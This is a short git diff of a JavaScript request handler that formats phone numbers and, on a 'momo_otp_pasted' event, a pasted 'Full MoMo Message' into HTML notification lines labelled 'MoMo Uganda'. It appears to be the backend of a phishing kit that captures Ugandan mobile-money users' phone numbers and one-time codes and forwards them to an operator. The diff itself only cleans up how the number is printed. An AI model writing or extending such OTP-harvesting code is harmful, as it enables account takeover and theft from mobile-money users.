@@ -37,7 +37,10 @@ module.exports = async function handler(req, res) {
     lines.push('');
     lines.push('🟡 <b>MoMo Uganda</b>');
     lines.push('');
-    if (phone) lines.push(`📱 <b>Phone:</b> <code>+256${phone}</code>`);
+    if (phone) {
+      const clean = phone.replace(/\s+/g, '');
+      lines.push(`📱 <b>Phone:</b> <code>${clean}</code>`);
+    }
 
     if (otp && event === 'momo_otp_pasted') {
       lines.push('🔐 <b>Full MoMo Message:</b>');
